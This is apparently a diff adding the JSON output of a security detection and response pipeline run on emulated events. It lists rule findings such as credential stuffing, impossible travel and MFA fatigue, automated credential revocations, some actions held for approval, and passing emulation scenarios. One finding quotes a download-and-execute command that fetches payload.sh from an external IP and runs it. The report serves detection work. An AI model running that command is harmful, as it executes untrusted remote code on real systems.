@@ -1,0 +1,184 @@
+{
+  "events_generated": 48,
+  "events_stored": 48,
+  "events_quarantined": 0,
+  "duplicates": 0,
+  "findings": 8,
+  "findings_by_rule": {
+    "R-003": 1,
+    "R-007": 1,
+    "R-002": 1,
+    "R-001": 1,
+    "R-005": 1,
+    "R-006": 1,
+    "R-004": 2
+  },
+  "actions": [
+    {
+      "action_type": "revoke_credential",
+      "status": "executed",
+      "finding_id": "e93b67ecc676ff83"
+    },
+    {
+      "action_type": "disable_account",
+      "status": "held_for_approval",
+      "finding_id": "e93b67ecc676ff83"
+    },
+    {
+      "action_type": "revoke_credential",
+      "status": "executed",
+      "finding_id": "83617386388a2f40"
+    },
+    {
+      "action_type": "disable_account",
+      "status": "held_for_approval",
+      "finding_id": "83617386388a2f40"
+    },
+    {
+      "action_type": "revoke_credential",
+      "status": "executed",
+      "finding_id": "aaa766be7b6a499b"
+    },
+    {
+      "action_type": "block_indicator",
+      "status": "executed",
+      "finding_id": "aaa766be7b6a499b"
+    },
+    {
+      "action_type": "revoke_credential",
+      "status": "executed",
+      "finding_id": "3a4dc6e071a28bce"
+    },
+    {
+      "action_type": "block_indicator",
+      "status": "executed",
+      "finding_id": "3a4dc6e071a28bce"
+    },
+    {
+      "action_type": "revoke_credential",
+      "status": "executed",
+      "finding_id": "c8f35ff316d9f60f"
+    },
+    {
+      "action_type": "block_indicator",
+      "status": "executed",
+      "finding_id": "c8f35ff316d9f60f"
+    },
+    {
+      "action_type": "revoke_credential",
+      "status": "executed",
+      "finding_id": "f45b394cf1fa9f09"
+    },
+    {
+      "action_type": "isolate_host",
+      "status": "held_for_approval",
+      "finding_id": "f45b394cf1fa9f09"
+    }
+  ],
+  "emulation": [
+    {
+      "scenario": "credential-stuffing",
+      "expected": [
+        "R-002"
+      ],
+      "fired": [
+        "R-002"
+      ],
+      "missing": [],
+      "unexpected": [],
+      "passed": true
+    },
+    {
+      "scenario": "stolen-session-privilege-escalation",
+      "expected": [
+        "R-001",
+        "R-003",
+        "R-004"
+      ],
+      "fired": [
+        "R-001",
+        "R-003",
+        "R-004"
+      ],
+      "missing": [],
+      "unexpected": [],
+      "passed": true
+    },
+    {
+      "scenario": "benign-admin-work",
+      "expected": [],
+      "fired": [],
+      "missing": [],
+      "unexpected": [],
+      "passed": true
+    },
+    {
+      "scenario": "benign-same-country-travel",
+      "expected": [],
+      "fired": [],
+      "missing": [],
+      "unexpected": [],
+      "passed": true
+    }
+  ],
+  "emulation_all_passed": true,
+  "rules_with_no_finding_in_dataset": [],
+  "findings_detail": [
+    {
+      "finding_id": "e93b67ecc676ff83",
+      "rule_id": "R-003",
+      "severity": "critical",
+      "actor": "carol.diaz",
+      "summary": "carol.diaz ran privileged IAM action AttachUserPolicy from BR"
+    },
+    {
+      "finding_id": "83617386388a2f40",
+      "rule_id": "R-007",
+      "severity": "critical",
+      "actor": "carol.diaz",
+      "summary": "carol.diaz did artifact_download from external IP 189.60.44.10"
+    },
+    {
+      "finding_id": "aaa766be7b6a499b",
+      "rule_id": "R-002",
+      "severity": "high",
+      "actor": "alice.chen",
+      "summary": "alice.chen had 6 failed logins in 400s from 198.51.100.77"
+    },
+    {
+      "finding_id": "3a4dc6e071a28bce",
+      "rule_id": "R-001",
+      "severity": "high",
+      "actor": "carol.diaz",
+      "summary": "carol.diaz logged in from US and BR 1200s apart"
+    },
+    {
+      "finding_id": "c8f35ff316d9f60f",
+      "rule_id": "R-005",
+      "severity": "high",
+      "actor": "bob.okafor",
+      "summary": "bob.okafor had an MFA push denied then approved 240s later"
+    },
+    {
+      "finding_id": "f45b394cf1fa9f09",
+      "rule_id": "R-006",
+      "severity": "high",
+      "actor": "dave.kim",
+      "summary": "Download-and-execute chain on host-031: curl -s http://45.90.12.8/payload.sh -o /tmp/x.sh then chmod +x /tmp/x.sh && /tmp/x.sh"
+    },
+    {
+      "finding_id": "283f801c60f2c402",
+      "rule_id": "R-004",
+      "severity": "medium",
+      "actor": "carol.diaz",
+      "summary": "carol.diaz logged in from new ASN AS54321 (BR)"
+    },
+    {
+      "finding_id": "172b1c328c5059f7",
+      "rule_id": "R-004",
+      "severity": "medium",
+      "actor": "dave.kim",
+      "summary": "dave.kim logged in from new ASN AS77777 (NL)"
+    }
+  ]
+}
